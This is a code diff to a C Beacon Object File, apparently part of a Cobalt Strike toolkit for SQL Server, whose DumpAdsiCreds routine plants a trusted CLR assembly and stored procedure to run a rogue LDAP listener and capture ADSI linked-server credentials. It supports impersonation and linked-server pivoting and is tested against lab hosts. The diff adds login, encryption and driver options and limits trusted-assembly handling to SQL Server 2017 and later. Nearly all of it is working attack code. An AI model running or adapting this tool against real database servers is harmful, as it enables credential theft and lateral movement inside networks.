@@ -36,7 +36,7 @@ void* RunThreadedQuery(LPVOID threadData) {
 	intFree(query);
 }
 
-void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, char* adsiServer, char* port)
+void DumpAdsiCreds(char* server, char* user, char* password, char* database, char* link, char* impersonate, char* adsiServer, char* port, BOOL encrypt, char* driver)
 {
     SQLHENV env			= NULL;
     SQLHSTMT stmt 		= NULL;
@@ -58,11 +58,11 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 
     if (link == NULL)
 	{
-		dbc = ConnectToSqlServer(&env, server, database);
+		dbc = ConnectToSqlServer(&env, server, user, password, database, encrypt, driver);
 	}
 	else
 	{
-		dbc = ConnectToSqlServer(&env, server, NULL);
+		dbc = ConnectToSqlServer(&env, server, user, password, NULL, encrypt, driver);
 	}
 
     if (dbc == NULL) {
@@ -134,51 +134,73 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	}
 
 	//
-	// Check if the assembly hash already exists in sys.trusted_assemblies
-	// and drop it if it does
+	// sys.trusted_assemblies only exists on SQL Server 2017+
+	// (where clr strict security was introduced)
 	//
-	if (AssemblyHashExists(stmt, LDAP_DLL_HASH, link, impersonate))
+	BOOL trustedAssemblies = TrustedAssembliesSupported(stmt, link, impersonate);
+	if (trustedAssemblies)
 	{
-		internal_printf("[!] Assembly hash already exists in sys.trusted_assesmblies\n");
-		internal_printf("[*] Dropping existing assembly hash before continuing\n");
-
-		//
-		// Close the cursor
-		//
-		ret = ODBC32$SQLCloseCursor(stmt);
-		if (!SQL_SUCCEEDED(ret)) {
-			internal_printf("[!] Failed to close cursor\n");
-			goto END;
-		}
-		
-		if (!DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate))
-		{
-			internal_printf("[!] Failed to drop existing assembly hash\n");
-			goto END;
-		}
-	}
-	else
-	{
-		//
-		// Close the cursor
-		//
-		ret = ODBC32$SQLCloseCursor(stmt);
-		if (!SQL_SUCCEEDED(ret)) {
-			internal_printf("[!] Failed to close cursor\n");
-			goto END;
-		}
+		internal_printf("[*] sys.trusted_assemblies exists, managing trusted assembly hash\n");
 	}
 
 	//
-	// Add the DLL to sys.trusted_assemblies
+	// close the cursor
 	//
-	if (!AddTrustedAssembly(stmt, dllPath, LDAP_DLL_HASH, link, impersonate))
-	{
-		internal_printf("[!] Failed to add trusted assembly\n");
+	ret = ODBC32$SQLCloseCursor(stmt);
+	if (!SQL_SUCCEEDED(ret)) {
+		internal_printf("[!] Failed to close cursor\n");
 		goto END;
 	}
 
-	internal_printf("[*] Added SHA-512 hash for DLL to sys.trusted_assemblies with the name \"%s\"\n", dllPath);
+	if (trustedAssemblies)
+	{
+		//
+		// Check if the assembly hash already exists in sys.trusted_assemblies
+		// and drop it if it does
+		//
+		if (AssemblyHashExists(stmt, LDAP_DLL_HASH, link, impersonate))
+		{
+			internal_printf("[!] Assembly hash already exists in sys.trusted_assesmblies\n");
+			internal_printf("[*] Dropping existing assembly hash before continuing\n");
+
+			//
+			// Close the cursor
+			//
+			ret = ODBC32$SQLCloseCursor(stmt);
+			if (!SQL_SUCCEEDED(ret)) {
+				internal_printf("[!] Failed to close cursor\n");
+				goto END;
+			}
+
+			if (!DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate))
+			{
+				internal_printf("[!] Failed to drop existing assembly hash\n");
+				goto END;
+			}
+		}
+		else
+		{
+			//
+			// Close the cursor
+			//
+			ret = ODBC32$SQLCloseCursor(stmt);
+			if (!SQL_SUCCEEDED(ret)) {
+				internal_printf("[!] Failed to close cursor\n");
+				goto END;
+			}
+		}
+
+		//
+		// Add the DLL to sys.trusted_assemblies
+		//
+		if (!AddTrustedAssembly(stmt, dllPath, LDAP_DLL_HASH, link, impersonate))
+		{
+			internal_printf("[!] Failed to add trusted assembly\n");
+			goto END;
+		}
+
+		internal_printf("[*] Added SHA-512 hash for DLL to sys.trusted_assemblies with the name \"%s\"\n", dllPath);
+	}
 
 	//
 	// Ensure procedure and assembly names do not already exist
@@ -202,7 +224,7 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	{
 		internal_printf("[!] Failed to create custom assembly\n");
 		internal_printf("[*] Cleaning up...\n");
-		DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+		if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
 		DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
 		goto END;
 	}
@@ -211,7 +233,14 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	// Create the stored procedure
 	//
 	internal_printf("[*] Loading LDAP server assembly into a new CLR runtime routine \"%s\"\n", function);
-	CreateAssemblyStoredProc(stmt, assemblyName, function, TRUE, link, impersonate);
+	if (!CreateAssemblyStoredProc(stmt, assemblyName, function, NULL, TRUE, link, impersonate))
+	{
+		internal_printf("[!] Failed to create CLR runtime routine\n");
+		internal_printf("[*] Cleaning up...\n");
+		if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+		DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
+		goto END;
+	}
 
 	//
 	// Clear the cursor
@@ -225,7 +254,7 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	{
 		internal_printf("[!] Unable to load LDAP server assembly into custom CLR runtime routine\n");
 		internal_printf("[*] Cleaning up...\n");
-		DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+		if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
 		DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
 		goto END;
 	}
@@ -245,17 +274,17 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	internal_printf("[*] Creating a second connection to the SQL server for threaded query\n");
 	if (link == NULL)
 	{
-		dbc2 = ConnectToSqlServer(&env2, server, database);
+		dbc2 = ConnectToSqlServer(&env2, server, user, password, database, encrypt, driver);
 	}
 	else
 	{
-		dbc2 = ConnectToSqlServer(&env2, server, NULL);
+		dbc2 = ConnectToSqlServer(&env2, server, user, password, NULL, encrypt, driver);
 	}
 
     if (dbc2 == NULL) {
 		internal_printf("[!] Failed to create second connection\n");
 		internal_printf("[*] Cleaning up...\n");
-		DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+		if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
 		DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
 		goto END;
 	}
@@ -286,7 +315,7 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	{
 		internal_printf("[!] Failed to create new thread\n");
 		internal_printf("[*] Cleaning up...\n");
-		DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+		if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
 		DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
 		goto END;
 	}
@@ -349,7 +378,7 @@ void DumpAdsiCreds(char* server, char* database, char* link, char* impersonate, 
 	// Cleanup before we exit
 	//
 	internal_printf("\n[*] Cleaning up...\n");
-	DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
+	if (trustedAssemblies) DeleteTrustedAssembly(stmt, LDAP_DLL_HASH, link, impersonate);
 	DeleteTrustedAssemblyResources(stmt, assemblyName, function, TRUE, link, impersonate);
 
 
@@ -371,11 +400,15 @@ VOID go(
 ) 
 {
 	char* server;
+	char* user;
+	char* password;
 	char* database;
 	char* link;
 	char* impersonate;
 	char* adsiServer;
 	char* port;
+	BOOL encrypt	= TRUE;
+	char* driver 	= NULL;
 	
 	//
 	// parse beacon args 
@@ -383,16 +416,23 @@ VOID go(
 	datap parser;
 	BeaconDataParse(&parser, Buffer, Length);
 	server	 	= BeaconDataExtract(&parser, NULL);
+	user	 	= BeaconDataExtract(&parser, NULL);
+	password	= BeaconDataExtract(&parser, NULL);
 	database 	= BeaconDataExtract(&parser, NULL);
 	link 		= BeaconDataExtract(&parser, NULL);
 	impersonate = BeaconDataExtract(&parser, NULL);
 	adsiServer 	= BeaconDataExtract(&parser, NULL);
 	port		= BeaconDataExtract(&parser, NULL);
+	encrypt = BeaconDataInt(&parser) == 0;
+	driver = BeaconDataExtract(&parser, NULL);
 
 	server = *server == 0 ? "localhost" : server;
+	user = *user == 0 ? NULL : user;
+	password = *password == 0 ? NULL : password;
 	database = *database == 0 ? "master" : database;
 	link = *link  == 0 ? NULL : link;
 	impersonate = *impersonate == 0 ?  NULL : impersonate;
+	driver = (driver == NULL || *driver == 0) ? NULL : driver;
 
 	if(!bofstart())
 	{
@@ -404,7 +444,7 @@ VOID go(
 		return;
 	}
 
-	DumpAdsiCreds(server, database, link, impersonate, adsiServer, port);
+	DumpAdsiCreds(server, user, password, database, link, impersonate, adsiServer, port, encrypt, driver);
 	printoutput(TRUE);
 };
 
@@ -413,13 +453,13 @@ VOID go(
 int main()
 {
 	internal_printf("============ BASE TEST ============\n\n");
-	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", "master", NULL, NULL, "ADSIr", "4444");
+	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", NULL, NULL, "master", NULL, NULL, "ADSIr", "4444", TRUE, NULL);
 
 	internal_printf("\n\n============ IMPERSONATE TEST ============\n\n");
-	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", "master", NULL, "sa", "ADSIr", "4444");
+	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", NULL, NULL, "master", NULL, "sa", "ADSIr", "4444", TRUE, NULL);
 
 	internal_printf("\n\n============ LINK TEST ============\n\n");
-	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", "master", "BRAAVOS", NULL, "ADSIEssos", "4444");
+	DumpAdsiCreds("castelblack.north.sevenkingdoms.local", NULL, NULL, "master", "BRAAVOS", NULL, "ADSIEssos", "4444", TRUE, NULL);
 }
 
 #endif
